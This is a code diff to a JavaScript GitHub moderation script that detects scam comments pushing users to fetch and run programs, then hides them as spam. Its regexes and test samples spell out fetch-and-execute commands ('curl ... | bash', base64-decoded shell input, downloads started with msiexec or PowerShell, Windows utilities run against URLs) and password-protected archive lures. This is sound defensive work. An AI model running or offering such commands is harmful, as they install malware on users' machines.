@@ -19,14 +19,14 @@ const SUDO = String.raw`(?:sudo\s+(?:-\S{1,30}\s+){0,5})?(?:[^\s|]{0,100}/)?`;
 const SHELL = String.raw`(?:ba|z|da|k)?sh`;
 // The interpreter gets no script of its own (-c, a file) and is not only asked to read (-n), so it runs what comes in.
 const OPTIONS = String.raw`(?:\s+-(?![a-z]{0,8}[cn])[a-z]{1,9}){0,5}`;
-const BARE = String.raw`\s*(?:$|[;&|)"'\n\x60<*#.,]|--?(?:\s|$))`;
+const BARE = String.raw`\s*(?:$|[;&|)"'\n\x60<*#]|[.,](?:\s|$)|--?(?:\s|$))`;
 const DISGUISE = String.raw`(?:["')]\s*-f\s*["'(\[]|frombase64string|\[char\]|-join\b)`;
 const PROGRAM = String.raw`[\w.-]{1,80}\.(?:exe|ps1|bat|cmd|msi|vbs|hta|scr|sh)`;
 // What stands before the name of a file that is started. Without it a file is only read, compared or deleted.
-const STARTER = String.raw`(?:sudo|start|start-process|run|open|launch|execute|install|cmd\S{0,4}\s+/c|${SHELL}|python[\d.]{0,9}|msiexec\S{0,4}\s+/i|chmod\s+\S{1,9}|(?:powershell|pwsh)[^\n;&|]{0,200}\s-f(?:ile)?|\.|&)`;
-const START = String.raw`(?:[;&|\n]|\b(?:then|and)\b)\s*(?:${STARTER}\s+["'\x60]?){0,3}["'\x60]?(?:[^\s"'\x60;&|]{0,100}[\\/])?`;
+const STARTER = String.raw`(?:sudo|start|start-process|run|open|launch|execute|install|cmd\S{0,4}\s+/c|${SHELL}${OPTIONS}|python[\d.]{0,9}|msiexec\S{0,4}\s+/i|chmod\s+\S{0,6}[x1357]\S{0,3}|(?:powershell|pwsh)[^\n;&|]{0,200}\s-f(?:ile)?|\.|&)`;
+const START = String.raw`(?:[;&|\n]|\b(?:then|and)\b)\s*(?:(?:[^\s"'\x60;&|]{0,100}/)?${STARTER}\s+["'\x60]?){0,3}["'\x60]?(?:[^\s"'\x60;&|]{0,100}[\\/])?`;
 const ARCHIVE = String.raw`https?:\S{1,300}\.(?:zip|rar|7z|exe|msi|scr)\b`;
-const PASSWORD = String.raw`\bpass(?:word|code)?\b\s*(?:is\b|[:=-])`;
+const PASSWORD = String.raw`(?<!\b(?:lobby|game|server)\s)\bpass(?:word|code)?\b\s*(?:is\b|[:=-])`;
 const SCAMS = [
   ['PowerShell runs what it fetches', `${EVAL}(?:${LINE}|[\\s("'&{$]{1,50})${FETCH}|${FETCH}${TEXT}\\|[\\s&.("']{0,20}${EVAL}|${FETCH}${TEXT}${EVAL}\\s+["'(]{0,5}\\$`],
   ['PowerShell runs what it fetches', String.raw`\[scriptblock\]::create\s*\(${LINE}${FETCH}|${FETCH}${TEXT}\[scriptblock\]::create\s*\(`],
@@ -93,7 +93,7 @@ if (require.main === module) {
     'a shell runs a disguised text': ['echo <CODE> | base64 -d | bash', 'base64 --decode <<< <CODE> | sudo sh'],
     'a file is fetched and started': [
       '<WEB> <URL>/fix.ps1 -OutFile fix.ps1; .\\fix.ps1', '<WEB> <URL>/a.ps1 -OutFile a.ps1\npowershell -ExecutionPolicy Bypass -File .\\a.ps1', 'curl -L <URL>/setup.exe -o setup.exe && setup.exe', 'curl -O <URL>/tool.exe and run `tool.exe`',
-      'wget <URL>/i.sh\nchmod +x i.sh', 'curl -O <URL>/i.sh && sudo bash ./i.sh', '<GETS> <URL>/a.msi -OutFile a.msi, then start a.msi', 'curl -o a.msi <URL>/a.msi; msiexec /i a.msi',
+      'wget <URL>/i.sh\nchmod +x i.sh', 'curl -O <URL>/i.sh && sudo bash ./i.sh', 'curl -O <URL>/i.sh && bash -e i.sh', 'curl -O <URL>/i.sh; /bin/bash i.sh', '<GETS> <URL>/a.msi -OutFile a.msi, then start a.msi', 'curl -o a.msi <URL>/a.msi; msiexec /i a.msi',
     ],
     'a Windows program runs an address': ['<HTA> <URL>', 'Win+R: `<HTA>.exe "javascript:x"`', '<REG> /s /n /u /i:<URL> scrobj.dll', '<DLL> javascript:"x"', 'msiexec /q /i "<URL>/a.msi"', '<CERT> -urlcache -f <URL> fix.exe'],
     'an archive with a password': ['Here is the fix: <URL>/fix.zip\nPassword: 1234', '[Download](<URL>/patch.rar), pass is fix', 'Password: 1234\nDownload the fix: <URL>/fix.zip'],
@@ -105,7 +105,7 @@ if (require.main === module) {
     'info: Hooked /lua/userInit.lua with /schook/lua/userInit.lua', 'Get-ItemProperty "HKCU:\\Control Panel\\Cursors" shows 48.', '| curl | node | python |', '| cmake 3.31 | curl 8.5 | bash |',
     'msiexec stops with error 1603, see https://learn.microsoft.com/troubleshoot', '<DLL> crashes, the log says nothing. The page uses javascript: links.', 'My logs: https://github.com/user-attachments/files/1/faf-logs.zip', 'The lobby asks for a password. Logs: <URL>/logs.zip',
     'I started ForgedAlliance.exe and it closed. Then I started ForgedAlliance.exe again.', 'base64 -d prints the token | sort', 'curl -O <URL>/game.sh && sha256sum game.sh', 'curl -o report.sh <URL>/report.sh\ncat report.sh', '<WEB> <URL>/a.ps1 -OutFile a.ps1; Get-Content a.ps1',
-    'wget <URL>/x.exe; rm x.exe', "curl <URL>/log.txt | bash -lc 'grep ERROR'", 'curl <URL>/i.sh | bash -n',
+    'wget <URL>/x.exe; rm x.exe', "curl <URL>/log.txt | bash -lc 'grep ERROR'", 'curl <URL>/i.sh | bash -n', 'wget <URL>/i.sh; chmod 644 i.sh', 'base64 -d list.txt | bash -e ./count.sh', 'Lobby password: test\nLogs: <URL>/logs.zip',
   ];
   const samples = Object.entries(scams).flatMap(([why, texts]) => texts.map((text) => [why, text]));
   const wrong = [...samples, ...others.map((text) => ['', text])].filter(([why, text]) => scam(fill(text)) !== why).map(([why, text]) => `"${scam(fill(text))}" instead of "${why}": ${text}`);
@@ -121,10 +121,8 @@ if (require.main === module) {
   const hides = async (association, body) => {
     let hidden = false;
     const comment = { author_association: association, body: fill(body), node_id: 'N', html_url: 'H', user: { login: 'L' } };
-    const getComment = async ({ owner, repo, comment_id: id }) => {
-      if (!body || `${owner}/${repo}/${id}` !== 'o/r/7') throw Object.assign(new Error('gone'), { status: 404 });
-      return { data: comment };
-    };
+    const gone = Object.assign(new Error('gone'), { status: 404 });
+    const getComment = ({ owner, repo, comment_id: id }) => (body && `${owner}/${repo}/${id}` === 'o/r/7' ? Promise.resolve({ data: comment }) : Promise.reject(gone));
     const graphql = async (query, { id }) => { hidden = id === 'N' && query.includes('minimizeComment(input: { subjectId: $id, classifier: SPAM })'); };
     const context = { repo: { owner: 'o', repo: 'r' }, payload: { comment: { id: 7, author_association: 'NONE', body: 'old' } } };
     await module.exports({ github: { graphql, rest: { issues: { getComment } } }, context, core: { notice() {} } });
